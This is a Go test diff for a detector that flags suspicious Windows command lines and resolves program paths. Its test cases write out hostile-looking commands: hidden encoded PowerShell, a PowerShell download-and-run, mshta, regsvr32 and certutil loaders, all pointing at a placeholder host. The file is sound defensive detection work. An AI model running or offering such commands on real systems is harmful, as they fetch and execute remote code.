@@ -227,3 +227,39 @@ func TestUnixPathsUseSlashRules(t *testing.T) {
 		}
 	}
 }
+
+func TestWinSuspicious(t *testing.T) {
+	for _, tc := range []struct {
+		cmd  string
+		want []string
+	}{
+		{`"C:\Users\dev\AppData\Local\Temp\x7\upd.exe" /silent`, []string{"temp folder"}},
+		{`powershell.exe -NoP -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA`, []string{"encoded PowerShell", "hidden PowerShell"}},
+		{`powershell -c "iex (New-Object Net.WebClient).DownloadString('https://x.invalid/a')"`, []string{"download-and-run"}},
+		{`mshta.exe "https://x.invalid/a.hta"`, []string{"script loader"}},
+		{`regsvr32 /s /n /u /i:https://x.invalid/a.sct scrobj.dll`, []string{"script loader"}},
+		{`certutil -urlcache -split -f https://x.invalid/a.exe a.exe`, []string{"downloader"}},
+		{`wscript.exe "C:\Users\dev\AppData\Roaming\x\run.vbs"`, []string{"script from user folder"}},
+		{`"C:\Users\dev\AppData\Local\Microsoft\Teams\Update.exe" --processStart "Teams.exe"`, nil},
+		{`"C:\Program Files\Docker\Docker\Docker Desktop.exe" -Autostart`, nil},
+		{`C:\Windows\system32\SecurityHealthSystray.exe`, nil},
+	} {
+		if got := oskit.WinSuspicious(oskit.WinProgram(tc.cmd), tc.cmd); !slices.Equal(got, tc.want) {
+			t.Errorf("WinSuspicious(%q) = %v, want %v", tc.cmd, got, tc.want)
+		}
+	}
+	for in, want := range map[string]string{
+		`"C:\Program Files\X\x.exe" -a`:                `C:\Program Files\X\x.exe`,
+		`C:\Program Files\X\x.exe -a`:                  `C:\Program Files\X\x.exe`,
+		`%SystemRoot%\System32\svchost.exe -k netsvcs`: `C:\Windows\System32\svchost.exe`,
+		`\SystemRoot\System32\drivers\x.sys`:           `C:\Windows\System32\drivers\x.sys`,
+		`\??\C:\Users\dev\AppData\Local\x\svc.exe`:     `C:\Users\dev\AppData\Local\x\svc.exe`,
+	} {
+		if got := oskit.WinProgram(in); got != want {
+			t.Errorf("WinProgram(%q) = %q, want %q", in, got, want)
+		}
+	}
+	if !oskit.UserWritable(`C:\Users\dev\AppData\Local\x\svc.exe`) || oskit.UserWritable(`C:\Program Files\X\x.exe`) {
+		t.Error("UserWritable")
+	}
+}
